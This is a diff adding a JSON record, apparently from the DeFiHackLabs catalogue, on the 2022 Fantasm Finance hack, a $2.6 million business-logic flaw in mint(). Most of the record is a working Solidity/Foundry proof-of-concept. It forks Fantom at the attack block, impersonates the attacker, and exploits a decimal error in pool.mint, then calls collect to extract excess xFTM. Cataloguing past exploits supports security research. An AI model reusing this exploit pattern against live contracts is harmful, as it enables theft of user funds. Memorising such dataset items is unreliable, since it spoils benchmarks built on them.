@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220309_fantasm_finance",
+  "slug": "fantasmfinance_businesslogicin",
+  "vuln_type": "Business logic in mint()",
+  "protocol_name": "Fantasm Finance",
+  "attack_date": "2022-03-09",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Fantasm Finance - Business logic in mint() - Lost: $2.6 million - Lost: $2.6 million",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    CheatCodes cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IERC20 fsm = IERC20(0xaa621D2002b5a6275EF62d7a065A865167914801);\n    IERC20 xFTM = IERC20(0xfBD2945D3601f21540DDD85c29C5C3CaF108B96F);\n    Pool pool = Pool(payable(0x880672AB1d46D987E5d663Fc7476CD8df3C9f937));\n    address attacker = 0x9362e8cF30635de48Bdf8DA52139EEd8f1e5d400;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"fantom\", 32_971_742); //fork fantom block number 32971742\n    }\n\n    function testExploit() public {\n        cheat.prank(0x9362e8cF30635de48Bdf8DA52139EEd8f1e5d400);\n        fsm.transfer(address(this), 100_000_000_000_000_000_000);\n        emit log_named_uint(\"Before exploit, xFTM  balance of attacker:\", xFTM.balanceOf(address(this)));\n        fsm.approve(address(pool), type(uint256).max);\n        pool.mint(100_000_000_000_000_000_000, 1); // Due to the decimal error, the _xftmOut is bigger than it is supposed to be.\n        cheat.roll(32_971_743);\n        pool.collect();\n        emit log_named_uint(\"After exploit, xFTM  balance of attacker:\", xFTM.balanceOf(address(this)));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-03/Fantasm_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$2.6 million"
+  }
+}
